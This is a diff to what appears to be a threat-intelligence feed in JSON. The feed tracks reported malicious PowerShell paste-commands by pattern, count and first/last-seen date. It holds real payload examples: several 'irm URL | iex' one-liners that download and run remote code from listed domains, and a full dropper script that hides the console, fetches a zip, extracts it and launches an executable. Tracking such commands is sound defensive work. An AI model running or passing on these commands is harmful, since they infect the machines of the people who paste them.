@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 85,
-    "ReportCount": 85,
-    "FirstSeen": "2026-11-25T02:32:07.384000+00:00",
+    "DistinctPayloadCount": 84,
+    "ReportCount": 84,
+    "FirstSeen": "2026-11-25T13:44:20.329000+00:00",
     "LastSeen": "2026-12-01T14:37:03.335000+00:00",
     "ReportIds": [
-      "cmwvictk00ep70nmlz5fj9rod",
       "cmww6dan60g7a0nml31wlxszd",
       "cmwwbwpru0j9h0nmlgq3fci7c",
       "cmwwj0nvv000e0omlrzpsql9i",
@@ -176,8 +175,7 @@
       "irm 'codes-veri.beer/f4770c7669b070db'|iex;",
       "irm 'codes-veri.beer/f56be45e46ee6638'|iex;",
       "irm 'codes-veri.beer/f875d107716de394'|iex;",
-      "irm 'codes-veri.beer/ff9fd1f2d506d298'|iex;",
-      "irm 'img-codes-cloude[.]info/41d88dcc57a5f96c'|iex;"
+      "irm 'codes-veri.beer/ff9fd1f2d506d298'|iex;"
     ]
   },
   {
@@ -351,9 +349,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 8,
-    "ReportCount": 181,
+    "ReportCount": 182,
     "FirstSeen": "2026-11-25T03:38:55.024000+00:00",
-    "LastSeen": "2026-12-01T21:26:07.024000+00:00",
+    "LastSeen": "2026-12-02T02:40:25.934000+00:00",
     "ReportIds": [
       "cmwvkqpwc0f2d0nmlhlwvocin",
       "cmwvxf3vm0g3x0nmlspmepj55",
@@ -535,7 +533,8 @@
       "cmx57hp1206i80omlw7qoyzb6",
       "cmx57hrzr06ih0omlot0lit41",
       "cmx57i2lu06lp0oml04h1xg32",
-      "cmx57i9a506my0omlwp3pjibe"
+      "cmx57i9a506my0omlwp3pjibe",
+      "cmx5iqgx906y60omloc96h98t"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
@@ -678,11 +677,10 @@
   {
     "Pattern": "$url = \"<URL>\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 47,
-    "FirstSeen": "2026-11-25T02:31:36.239000+00:00",
+    "ReportCount": 46,
+    "FirstSeen": "2026-11-25T08:32:28.216000+00:00",
     "LastSeen": "2026-11-26T17:12:23.951000+00:00",
     "ReportIds": [
-      "cmwvic5jb0enp0nmlyqy9objn",
       "cmwvv889y0fph0nmlsrt9wspk",
       "cmwvvoc4c0fqp0nmll1d42nu5",
       "cmwvvq22t0frz0nml38p11mni",
